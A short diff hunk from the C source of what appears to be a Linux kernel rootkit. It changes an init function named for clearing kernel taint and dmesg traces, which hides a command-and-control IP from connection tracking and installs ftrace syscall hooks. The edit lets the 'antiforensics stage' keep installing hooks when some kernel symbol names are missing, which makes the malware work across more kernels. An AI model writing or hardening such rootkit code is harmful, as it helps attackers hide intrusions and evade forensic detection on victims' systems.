@@ -2931,7 +2931,12 @@ notrace int clear_taint_dmesg_init(void) {
     (void)nch_lcs_0(); (void)nch_lcs_1(); (void)nch_lcs_2();
     (void)nch_lcs_3(); (void)nch_lcs_4(); (void)nch_lcs_5();
     hidden_conntrack_ip = in_aton(nch_c2_ip());
-    err = fh_install_hooks(hooks, ARRAY_SIZE(hooks));
+    /* Optional install: symbol names drift per kernel (5.4 names the ia32
+     * pread64 wrapper __ia32_sys_pread64, not __ia32_sys_ia32_pread64), and
+     * one missing name must not abort the whole antiforensics stage — the
+     * hooks that DO resolve still install. A real registration failure
+     * still surfaces (fh_install_hooks_optional returns non-ENOENT). */
+    err = fh_install_hooks_optional(hooks, ARRAY_SIZE(hooks));
     if (err)
         return err;
     aff_cache_build();
